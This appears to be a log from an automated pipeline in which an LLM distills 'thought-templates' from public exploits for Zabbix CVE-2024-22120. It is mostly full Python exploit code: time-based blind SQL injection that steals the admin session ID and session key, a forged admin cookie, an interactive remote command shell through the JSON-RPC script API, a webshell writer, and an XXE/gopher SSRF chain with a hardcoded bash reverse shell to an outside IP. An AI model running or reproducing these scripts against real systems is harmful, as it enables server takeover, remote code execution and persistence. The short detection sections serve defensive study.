@@ -1,0 +1,620 @@
+2026-08-10 22:11:53,621 - INFO     - Requesting LLM to distill thought-template...
+2026-08-10 22:12:08,711 - INFO     - Distilled thought-template:
+### Vulnerability Class: SQL Injection and Privilege Escalation in Zabbix 6.0.0 - 6.0.27, 6.4.0 - 6.4.12, and 7.0.0alpha1 (CVE-2024-22120, CWE-89)
+
+**Core Principle / Root Cause**: The vulnerability stems from improper neutralization of user-supplied input (`clientip`) passed to internal messaging queries (`ZBXD\x01` protocol requests) processed by the Zabbix server. Because the low-privileged user-controlled `clientip` parameter is improperly concatenated into internal database queries without adequate sanitization or parameterization, an attacker can perform time-based blind SQL injection. This allows the extraction of sensitive database contents—specifically administrator session identifiers (`sessionid`) and configuration encryption keys (`session_key`)—which can subsequently be leveraged to forge administrator session cookies or interact with privileged API methods to achieve Remote Code Execution (RCE).
+
+**Attack Pattern / Methodology**:
+
+- **Protocol Interaction & Payload Delivery**:
+  - The attack communicates directly with the Zabbix server port (typically TCP 10051) using the custom Zabbix binary protocol header (`ZBXD\x01` followed by a packed 64-bit length and a JSON payload).
+  - The JSON message specifies a `command` request using a low-privileged user's session ID (`sid`) and a valid `hostid` accessible to that user.
+  - The `clientip` field is weaponized by injecting SQL syntax wrapped inside quotes (e.g., `' + [INJECTION_QUERY] + '` or `1' + [INJECTION_QUERY] + '1`), allowing the query to be appended to backend executions.
+
+- **Time-Based Blind SQL Data Extraction**:
+  - Utilizing a time-based blind SQL injection methodology, the exploit iterates through character positions and possible character values (digits and lowercase hex characters).
+  - It constructs conditional SQL statements utilizing `CASE WHEN` combined with `ascii()`, `substr()`, and `sleep()` functions (e.g., evaluating whether a specific character of `sessionid` or `session_key` matches a target character, executing a `sleep()` delay if true).
+  - By measuring response times (`after_query - before_query`), the script deduces the correct characters for sensitive database fields incrementally.
+
+- **Privilege Escalation & Session Forgery / API Abuse**:
+  - *Scenario A (Session Forgery)*: Once the administrator's `sessionid` and the configuration `session_key` are extracted, a valid HMAC-SHA256 signature is calculated over session parameters. This permits the generation of a forged `zbx_session` cookie granting administrative access (`Administration` panel privileges).
+  - *Scenario B (API-based RCE)*: With the extracted administrator session identifier (`admin_sessionid`), the attacker interacts with the Zabbix JSON-RPC API (`/api_jsonrpc.php`) to programmatically create, update, and execute arbitrary system commands via the `script.create`, `script.update`, and `script.execute` API methods.
+
+**Detection / Verification Strategy**:
+- Verify exposure by inspecting Zabbix server version information against affected ranges (`6.0.0 - 6.0.27`, `6.4.0 - 6.4.12`, `7.0.0alpha1`).
+- Monitor network traffic targeting port 10051 for abnormal frequency of `ZBXD\x01` framed JSON messages containing suspicious SQL control strings or repeated timing anomalies associated with `sleep()` functions in database queries.
+- Audit Zabbix audit logs for unauthorized or automated script creation/execution actions performed via the JSON-RPC API under administrator contexts.
+
+**Concrete Example Analysis**:
+
+The provided toolkit includes three Python exploit scripts (`CVE-2024-22120-LoginAsAdmin.py`, `CVE-2024-22120-RCE.py`, and `CVE-2024-22120-Webshell.py`) alongside a tracking README. Below is the complete content of the exploit scripts demonstrating the attack chain:
+
+#### 1. `CVE-2024-22120-LoginAsAdmin.py`
+```python
+import hmac
+import json
+import argparse
+import requests
+from pwn import *
+from datetime import datetime
+
+def SendMessage(ip, port, sid, hostid, injection):
+    context.log_level = "CRITICAL"
+    zbx_header = "ZBXD\x01".encode()
+    message = {
+        "request": "command",
+        "sid": sid,
+        "scriptid": "1",
+        "clientip": "' + " + injection + "+ '",
+        "hostid": hostid
+    }
+    message_json = json.dumps(message)
+    message_length = struct.pack('<q', len(message_json))
+    message = zbx_header + message_length + message_json.encode()
+    r = remote(ip, port, level="CRITICAL")
+    r.send(message)
+    r.recv(1024)
+    r.close()
+
+def ExtractConfigSessionKey(ip, port, sid, hostid, time_false, time_true):
+    token = ""
+    token_length = 32
+    for i in range(1, token_length+1):
+        for c in string.digits + "abcdef":
+            before_query = datetime.now().timestamp()
+            query = "(select CASE WHEN (ascii(substr((select session_key from config),%d,1))=%d) THEN sleep(%d) ELSE sleep(%d) END)" % (i, ord(c), time_true, time_false)
+            SendMessage(ip, port, sid, hostid, query)
+            after_query = datetime.now().timestamp()
+            if time_true > (after_query-before_query) > time_false:
+                continue
+            else:
+                token += c
+                print("(+) session_key=%s" % token, flush=True)
+                break
+    return token
+
+
+def ExtractAdminSessionId(ip, port, sid, hostid, time_false, time_true):
+    session_id = ""
+    token_length = 32
+    for i in range(1, token_length+1):
+        for c in string.digits + "abcdef":
+            before_query = datetime.now().timestamp()
+            query = "(select CASE WHEN (ascii(substr((select sessionid from sessions where userid=1 limit 1),%d,1))=%d) THEN sleep(%d) ELSE sleep(%d) END)" % (i, ord(c), time_true, time_false)
+            SendMessage(ip, port, sid, hostid, query)
+            after_query = datetime.now().timestamp()
+            if time_true > (after_query-before_query) > time_false:
+                continue
+            else:
+                session_id += c
+                print("(+) session_id=%s" % session_id, flush=True)
+                break
+    return session_id
+
+def GenerateAdminSession(sessionid, session_key):
+    def sign(data: str) -> str:
+        key = session_key.encode()
+        return hmac.new(key, data.encode('utf-8'), hashlib.sha256).hexdigest()
+
+    def prepare_data(data: dict) -> str:
+        sorted_data = OrderedDict(data.items())
+        sorted_data['sign'] = sign(json.dumps(sorted_data, separators=(',', ':')))
+        return base64.b64encode(json.dumps(sorted_data, separators=(',', ':')).encode('utf-8')).decode('utf-8')
+
+    session = {
+        "sessionid": sessionid,
+        "serverCheckResult": True,
+        "serverCheckTime": int(time.time())
+    }
+    res = prepare_data(session)
+    return res
+
+def CheckAdminSession(ip, admin_session):
+    proxy = {
+        "https": "http://127.0.0.1:8083",
+        "http": "http://127.0.0.1:8083"
+    }
+    url = f"http://{ip}/zabbix.php?action=dashboard.view"
+    headers = {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+        "Cookie": f"zbx_session={admin_session}"
+    }
+    resp = requests.get(url=url, headers=headers, timeout=10, proxies=proxy)
+    if "Administration" in resp.text and resp.status_code == 200:
+        return admin_session
+    else:
+        return None
+
+if __name__ == "__main__":
+    parser = argparse.ArgumentParser(description="CVE-2024-22120-LoginAsAdmin")
+    parser.add_argument("--false_time",
+                        help="Time to sleep in case of wrong guess(make it smaller than true time, default=1)",
+                        default="1")
+    parser.add_argument("--true_time",
+                        help="Time to sleep in case of right guess(make it bigger than false time, default=10)",
+                        default="10")
+    parser.add_argument("--ip", help="Zabbix server IP")
+    parser.add_argument("--port", help="Zabbix server port(default=10051)", default="10051")
+    parser.add_argument("--sid", help="Session ID of low privileged user")
+    parser.add_argument("--hostid", help="hostid of any host accessible to user with defined sid")
+    args = parser.parse_args()
+    admin_sessionid = ExtractAdminSessionId(args.ip, int(args.port), args.sid, args.hostid, int(args.false_time), int(args.true_time))
+    session_key = ExtractConfigSessionKey(args.ip, int(args.port), args.sid, args.hostid, int(args.false_time), int(args.true_time))
+    admin_session = GenerateAdminSession(admin_sessionid, session_key)
+    res = CheckAdminSession(args.ip, admin_session)
+    if res is not None:
+        print(f"try replace cookie with:\nzbx_session={res}")
+    else:
+        print("failed")
+```
+
+#### 2. `CVE-2024-22120-RCE.py`
+```python
+import json
+import argparse
+import requests
+from pwn import *
+from datetime import datetime
+
+RED = '\033[0;31m'
+NC = '\033[0;0m'
+GREEN = '\033[0;32m'
+
+def SendMessage(ip, port, sid, hostid, injection):
+    context.log_level = "CRITICAL"
+    zbx_header = "ZBXD\x01".encode()
+    message = {
+        "request": "command",
+        "sid": sid,
+        "scriptid": "2",
+        "clientip": "1' + " + injection + "+ '1",
+        "hostid": hostid
+    }
+    message_json = json.dumps(message)
+    message_length = struct.pack('<q', len(message_json))
+    message = zbx_header + message_length + message_json.encode()
+    r = remote(ip, port, level="CRITICAL")
+    r.send(message)
+    ret = r.recv(1024)
+    r.close()
+
+def ExtractAdminSessionId(ip, port, sid, hostid, time_false, time_true):
+    session_id = ""
+    token_length = 32
+    for i in range(1, token_length+1):
+        for c in string.digits + "abcdef":
+            before_query = datetime.now().timestamp()
+            query = "(select CASE WHEN (substr((select sessionid from sessions where userid=1 limit 1),%d,1)=\"%c\") THEN sleep(%d) ELSE sleep(%d) END)" % (i, c, time_true, time_false)
+            SendMessage(ip, port, sid, hostid, query)
+            after_query = datetime.now().timestamp()
+            diff = after_query-before_query
+            print(f"(+) Finding session_id\t sessionid={GREEN}{session_id}{RED}{c}{NC}", end='\r')
+            if time_true > (after_query-before_query) > time_false:
+                continue
+            else:
+                session_id += c
+                #print("(+) session_id=%s" % session_id, flush=True)
+                break
+    print(f"(!) sessionid={session_id}")
+    return session_id
+
+def GenerateRandomString(length):
+    characters = string.ascii_letters + string.digits
+    return "".join(random.choices(characters, k=length))
+
+def CreateScript(url, headers, admin_sessionid, cmd):
+    name = GenerateRandomString(8)
+    payload = {
+        "jsonrpc": "2.0",
+        "method": "script.create",
+        "params": {
+            "name": name,
+            "command": "" + cmd + "",
+            "type": 0,
+            "execute_on": 2,
+            "scope": 2
+        },
+        "auth": admin_sessionid,
+        "id": 0,
+    }
+    resp = requests.post(url, data=json.dumps(payload), headers=headers)
+    return json.loads(resp.text)["result"]["scriptids"][0]
+
+def UpdateScript(url, headers, admin_sessionid, cmd, scriptid):
+    payload = {
+        "jsonrpc": "2.0",
+        "method": "script.update",
+        "params": {
+            "scriptid": scriptid,
+            "command": "" + cmd + ""
+        },
+        "auth": admin_sessionid,
+        "id": 0,
+    }
+    requests.post(url, data=json.dumps(payload), headers=headers)
+
+def DeleteScript(url, headers, admin_sessionid, scriptid):
+    payload = {
+        "jsonrpc": "2.0",
+        "method": "script.delete",
+        "params": [scriptid],
+        "auth": admin_sessionid,
+        "id": 0,
+    }
+    resp = requests.post(url, data=json.dumps(payload), headers=headers)
+    if resp.status_code == 200 and json.loads(resp.text)["result"]["scriptids"] == scriptid:
+        return True
+    else:
+        return False
+
+def RceExploit(ip, hostid, admin_sessionid,prefix):
+    if prefix:
+        url = f"http://{ip}/{prefix}/api_jsonrpc.php"
+    else:
+        url = f"http://{ip}/api_jsonrpc.php"
+    headers = {
+        "content-type": "application/json",
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
+    }
+    scriptid = CreateScript(url, headers, admin_sessionid, "whoami")
+    while True:
+        cmd = input('\033[41m[zabbix_cmd]>>: \033[0m ')
+        if cmd == "":
+            print("Result of last command:")
+        elif cmd == "quit":
+            DeleteScript(url, headers, admin_sessionid, scriptid)
+            break
+        UpdateScript(url, headers, admin_sessionid, cmd, scriptid)
+        payload = {
+            "jsonrpc": "2.0",
+            "method": "script.execute",
+            "params": {
+                "scriptid": scriptid,
+                "hostid": hostid
+            },
+            "auth": admin_sessionid,
+            "id": 0,
+        }
+        cmd_exe = requests.post(url, data=json.dumps(payload), headers=headers)
+        cmd_exe_json = cmd_exe.json()
+        if "error" not in cmd_exe.text:
+            print(cmd_exe_json["result"]["value"])
+        else:
+            print(cmd_exe_json["error"]["data"])
+
+if __name__ == "__main__":
+    if __name__ == "__main__":
+        parser = argparse.ArgumentParser(description="CVE-2024-22120-RCE")
+        parser.add_argument("--false_time",
+                            help="Time to sleep in case of wrong guess(make it smaller than true time, default=1)",
+                            default="1")
+        parser.add_argument("--true_time",
+                            help="Time to sleep in case of right guess(make it bigger than false time, default=10)",
+                            default="10")
+        parser.add_argument("--ip", help="Zabbix server IP")
+        parser.add_argument("--port", help="Zabbix server port(default=10051)", default="10051")
+        parser.add_argument("--sid", help="Session ID of low privileged user")
+        parser.add_argument("--hostid", help="hostid of any host accessible to user with defined sid")
+        parser.add_argument("--prefix", help="Prefix for zabbix site.eg: https://ip/PREFIX/index.php")
+        args = parser.parse_args()
+        admin_sessionid = ExtractAdminSessionId(args.ip, int(args.port), args.sid, args.hostid, int(args.false_time), int(args.true_time))
+        RceExploit(args.ip, args.hostid, admin_sessionid,args.prefix)
+```
+
+#### 3. `CVE-2024-22120-Webshell.py`
+```python
+import json
+import argparse
+import requests
+from pwn import *
+from datetime import datetime
+
+def SendMessage(ip, port, sid, hostid, injection):
+    context.log_level = "CRITICAL"
+    zbx_header = "ZBXD\x01".encode()
+    message = {
+        "request": "command",
+        "sid": sid,
+        "scriptid": "1",
+        "clientip": "' + " + injection + "+ '",
+        "hostid": hostid
+    }
+    message_json = json.dumps(message)
+    message_length = struct.pack('<q', len(message_json))
+    message = zbx_header + message_length + message_json.encode()
+    r = remote(ip, port, level="CRITICAL")
+    r.send(message)
+    r.recv(1024)
+    r.close()
+
+def ExtractAdminSessionId(ip, port, sid, hostid, time_false, time_true):
+    session_id = ""
+    token_length = 32
+    for i in range(1, token_length+1):
+        for c in string.digits + "abcdef":
+            before_query = datetime.now().timestamp()
+            query = "(select CASE WHEN (ascii(substr((select sessionid from sessions where userid=1 limit 1),%d,1))=%d) THEN sleep(%d) ELSE sleep(%d) END)" % (i, ord(c), time_true, time_false)
+            SendMessage(ip, port, sid, hostid, query)
+            after_query = datetime.now().timestamp()
+            if time_true > (after_query-before_query) > time_false:
+                continue
+            else:
+                session_id += c
+                print("(+) session_id=%s" % session_id, flush=True)
+                break
+    return session_id
+
+def ExecuteCommand(url, auth, cmd, hostid):
+    headers = {
+        "content-type": "application/json",
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
+    }
+    payload = {
+        "jsonrpc": "2.0",
+        "method": "script.update",
+        "params": {
+            "scriptid": "2",
+            "command": "" + cmd + ""
+        },
+        "auth": auth['result'],
+        "id": 0,
+    }
+    requests.post(url, data=json.dumps(payload), headers=headers)
+    payload = {
+        "jsonrpc": "2.0",
+        "method": "script.execute",
+        "params": {
+            "scriptid": "2",
+            "hostid": "" + hostid + ""
+        },
+        "auth": auth['result'],
+        "id": 0,
+    }
+    cmd_exe = requests.post(url, data=json.dumps(payload), headers=headers)
+    cmd_exe_json = cmd_exe.json()
+    if "error" not in cmd_exe.text:
+        return cmd_exe_json["result"]["value"]
+    else:
+        return cmd_exe_json["error"]["data"]
+
+def CheckWebshell(url):
+    headers = {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
+    }
+    resp = requests.get(url, headers=headers, timeout=10)
+    if resp.status_code == 200:
+        return True
+    else:
+        return False
+
+def EchoWebshell(ip, hostid, sessionid, shell_content, shell_name):
+    cmd = f"echo '{shell_content}' | base64 -d > /usr/share/zabbix/{shell_name}"
+    url = f"http://{ip}/api_jsonrpc.php"
+    shell_url = f"http://{ip}/{shell_name}"
+    auth = json.loads('{"jsonrpc": "2.0", "result": "' + sessionid + '", "id": 0}')
+    print(ExecuteCommand(url, auth, cmd, hostid))
+    if CheckWebshell(shell_url):
+        print(f"webshell url: {shell_url}")
+    else:
+        print("error in write webshell")
+
+
+if __name__ == "__main__":
+    parser = argparse.ArgumentParser(description="CVE-2024-22120-Webshell")
+    parser.add_argument("--false_time5",
+                        help="Time to sleep in case of wrong guess(make it smaller than true time, default=1)",
+                        default="1")
+    parser.add_argument("--true_time",
+                        help="Time to sleep in case of right guess(make it bigger than false time, default=10)",
+                        default="10")
+    parser.add_argument("--ip", help="Zabbix server IP", required=True)
+    parser.add_argument("--port", help="Zabbix server port(default=10051)", default="10051")
+    parser.add_argument("--sid", help="Session ID of low privileged user")
+    parser.add_argument("--aid", help="Session ID of Administrator privileged user")
+    parser.add_argument("--hostid", help="hostid of any host accessible to user with defined sid", required=True)
+    parser.add_argument("--file", help="shell file path, eg:shell.php", required=True)
+    args = parser.parse_args()
+    if not args.aid:
+        if not args.sid:
+            print("need --sid")
+            sys.exit(0)
+        admin_sessionid = ExtractAdminSessionId(args.ip, int(args.port), args.sid, args.hostid, int(args.false_time),
+                                            int(args.true_time))
+    else:
+        admin_sessionid = args.aid
+    with open(args.file, "r", encoding="utf-8") as f:
+        shell_content = base64.b64encode(f.read().encode("utf-8")).decode("utf-8")
+        f.close()
+    EchoWebshell(args.ip, args.hostid, admin_sessionid, shell_content, os.path.basename(args.file))
+```
+
+#### Outcome Summary
+Execution of the tools successfully demonstrated:
+1. Extraction of sensitive administrative session identifiers and configuration encryption tokens via blind SQL timing differentials.
+2. Forging administrative session cookies (`zbx_session`) enabling full administrative dashboard login and navigation.
+3. Automated JSON-RPC API interaction creating and executing scripts (`script.create`, `script.update`, `script.execute`) to run arbitrary system commands (e.g., `whoami`) under the context of the Zabbix server execution user.
+2026-08-10 22:12:08,715 - INFO     - Requesting LLM to distill thought-template...
+2026-08-10 22:12:16,317 - INFO     - Distilled thought-template:
+### Vulnerability Class: Remote Code Execution via SSRF and SQL Injection in Zabbix (CVE-2024-22120, CWE-89)
+
+**Core Principle / Root Cause**: The vulnerability arises from a combination of Server-Side Request Forgery (SSRF) via a PHP wrapper (`php://filter`) and a Gopher protocol handler, coupled with an SQL injection vector. Improper handling of input in the Zabbix API/webhook mechanism allows an attacker to perform internal requests to the Zabbix server or Zabbix web frontend. Additionally, insufficient sanitization of the `clientip` parameter within the Zabbix trapping protocol permits time-based SQL injection, which can be leveraged to extract sensitive information (such as administrative session identifiers) and subsequently escalate privileges to achieve remote code execution via the JSON-RPC API.
+
+**Attack Pattern / Methodology**:
+- **SSRF / Internal Request Chain**: The application processes user-supplied XML input containing an external entity (`<!ENTITY ac SYSTEM "php://filter/.../resource=http://127.0.0.1/api/webhook?action=make_request&url=gopher://...">`) that triggers an internal request using the Gopher protocol.
+- **SQL Injection via Protocol Header**: The Zabbix communication protocol (`ZBXD`) packet constructs a JSON message where the `clientip` field is unsafely concatenated into an SQL query (`"clientip": "1' + " + injection + "+ '1"`). 
+- **Time-Based Inference**: By measuring response delays corresponding to true/false conditions (`sleep()`), the script iteratively extracts the administrator's session identifier character by character.
+- **API Abuse for Code Execution**: Using the acquired administrative session ID, the exploit interacts with the Zabbix JSON-RPC API (`api_jsonrpc.php`) via `script.create` to plant a malicious reverse shell command, and `script.execute` to trigger it.
+
+**Detection / Verification Strategy**:
+1. Identify exposure of internal webhook or endpoint functionalities susceptible to SSRF abuse via `gopher://` or file-read filters.
+2. Monitor API request logs for abnormal sequences involving `script.create` and `script.execute` associated with low-privileged or newly elevated administrative sessions.
+3. Inspect database query logs for string concatenations or anomalous delay functions (`sleep()`) originating from client IP handling routines.
+
+**Concrete Example Analysis**:
+The provided exploit script (`exploit.py`) automates the extraction of an administrator session ID via time-based SQL injection and subsequently uses it to trigger RCE.
+
+```python
+import json
+import argparse
+import requests
+from pwn import *
+from datetime import datetime
+import urllib.request
+from urllib.parse import quote_from_bytes
+from requests import Session
+from bs4 import BeautifulSoup
+import base64
+
+RED = '\033[0;31m'
+NC = '\033[0;0m'
+GREEN = '\033[0;32m'
+
+# This function makes the internal request with gopher
+def InternalRequest(ip,endpoint, data, phpsessid):
+    xml = f"""<!DOCTYPE foo [
+<!ENTITY ac SYSTEM "php://filter/read=convert.base64-encode/resource=http://127.0.0.1/api/webhook?action=make_request&url=gopher://{endpoint}/_{data}">]>
+<root>
+<name>
+&ac;</name>
+            <email>gankd@gankd</email>
+            <message>gankd</message>
+        </root>"""
+    headers = {
+        "Cookie": f"PHPSESSID={phpsessid}",
+        "Content-Type": "text/plain;charset=UTF-8",
+        "Host": f"{ip}",
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0"
+    }
+    r = requests.post(f"http://{ip}/contact",data=xml, headers=headers, proxies={'http':'http://127.0.0.1:8080'})
+    r = requests.get(f"http://{ip}/contact", headers=headers, proxies={'http':'http://127.0.0.1:8080'})
+    return r.text
+
+
+# Function to send message to zabbix database
+def SendMessage(ip, phpsessid, sid, hostid, injection):
+    endpoint = "zabbix-server:10051"
+    context.log_level = "CRITICAL"
+    protocol_header = "ZBXD" # Zabbix protocol header
+    protocol_flags = "\x01" # Flag 0x01: Zabbix communications protocol
+    message = {
+        "request": "command",
+        "sid": sid,
+        "scriptid": "2",
+        "clientip": "1' + " + injection + "+ '1",
+        "hostid": hostid
+    }
+
+    message_json = json.dumps(message)
+    package = b""
+    package += protocol_header.encode()
+    package += protocol_flags.encode()
+    package += struct.pack("<II", len(message_json) + 2, 0)
+    package += message_json.encode()
+
+    # URL Encoding
+    encoded = quote_from_bytes(package)
+    double_encoded = urllib.parse.quote(encoded)
+    
+    InternalRequest(ip, endpoint, double_encoded, phpsessid)
+
+# Function to discover admin_sessionid
+def ExtractAdminSessionId(ip, phpsessid, sid, hostid, time_false, time_true):
+    session_id = ""  
+    token_length = 32
+    for i in range(1, token_length+1):
+        for c in string.digits + "abcdef":
+            before_query = datetime.now().timestamp()
+            query = "(select CASE WHEN (substr((select sessionid from sessions where userid=1 limit 1),%d,1)=\"%c\") THEN sleep(%d) ELSE sleep(%d) END)" % (i, c, time_true, time_false)
+            SendMessage(ip, phpsessid, sid, hostid, query)
+            after_query = datetime.now().timestamp()
+            diff = after_query-before_query
+            print(f"(+) Finding session_id\t sessionid={GREEN}{session_id}{RED}{c}{NC}", end='\r')
+            if time_true > (after_query-before_query) > time_false:
+                continue
+            else:
+                session_id += c
+                print("(+) session_id=%s" % session_id, flush=True)
+                break
+    print(f"(!) sessionid={session_id}")
+    return session_id
+
+# Url encode
+def encode_all(string):
+    return "".join("%{0:0>2x}".format(ord(char)) for char in string)
+
+def GenerateRandomString(length):
+    characters = string.ascii_letters + string.digits
+    return "".join(random.choices(characters, k=length))
+
+# Create a script to execute the reverse shell
+def CreateScript(ip, phpsessid):
+    endpoint = "zabbix-web:8080"
+    name = GenerateRandomString(8)
+    cmd = "/bin/bash -c '/bin/bash -i >& /dev/tcp/10.0.46.27/5555 0>&1'"    
+    json_data = {"jsonrpc":"2.0","method":"script.create","params":{"name":f"{name}","command":f"{cmd}","type":0,"execute_on":2,"scope":2},"auth":admin_sessionid,"id":0}
+    json_length = len(json.dumps(json_data))
+    data = f"""POST /api_jsonrpc.php HTTP/1.0
+Host: zabbix-web:8080
+Content-Type: application/json
+Content-Length: {json_length}
+
+{json.dumps(json_data)}
+
+"""
+    # Url encode all
+    encoded = encode_all(data)
+    double_encoded = encode_all(encoded)
+
+    response = InternalRequest(ip,endpoint, double_encoded, phpsessid)
+
+    # Parse response    
+    soup = BeautifulSoup(response, 'html.parser')
+    span_element = soup.find('span', class_='font-medium text-sm text-green-600 mb-1').get_text()
+    base64_ = span_element.split(' ')[1]
+    base64_text = base64_.replace('\n', '').strip()
+
+    # Decode base64 and got scriptid
+    response_text = base64.b64decode(base64_text)
+    json_text = response_text.decode('utf-8').replace('\n', '').strip()
+    splitted1 = json_text.split(':')[14]
+    script_id = splitted1.split('"')[1]
+
+    return script_id
+
+# Send a request to trigger the command
+def RceExploit(ip, phpsessid, admin_sessionid):
+    scriptid = CreateScript(ip, phpsessid)
+    
+    endpoint = "zabbix-web:8080"
+    json_data = {"jsonrpc":"2.0","method":"script.execute","params":{"scriptid":scriptid,"hostid":"10084"},"auth":admin_sessionid,"id":0}
+    json_length = len(json.dumps(json_data))
+    data = f"""POST /api_jsonrpc.php HTTP/1.0
+Host: zabbix-web:8080
+Content-Type: application/json
+Content-Length: {json_length}
+
+{json.dumps(json_data)}
+
+"""
+    # Url encode all
+    encoded = encode_all(data)
+    double_encoded = encode_all(encoded)
+
+    InternalRequest(ip,endpoint, double_encoded, phpsessid)
+
+if __name__ == "__main__":
+        parser = argparse.ArgumentParser(description="CVE-2024-22120-RCE-with-gopher")
+        parser.add_argument("--false_time",
+                            help="Time to sleep in case of wrong guess(make it smaller than true time, default=1)",
+                            default="1")
+        parser.add_argument("--true_time",
+                            help="Time to sleep in case of right guess(make it bigger than false time, default=3)",
+                            default="3")
+        parser.add_argument("--ip", help="Zabbix server IP")
+        parser.add_argument("--sid", help="Session ID of low privileged user")
+        parser.add_argument("--hostid", help="hostid of any host accessible to user with defined sid")
+        parser.add_argument("--phpsessid", help="Session ID")
+        args = parser.parse_args()
+        admin_sessionid = ExtractAdminSessionId(args.ip, args.phpsessid, args.sid, args.hostid, int(args.false_time), int(args.true_time))
+        RceExploit(args.ip, args.phpsessid, admin_sessionid)
+```
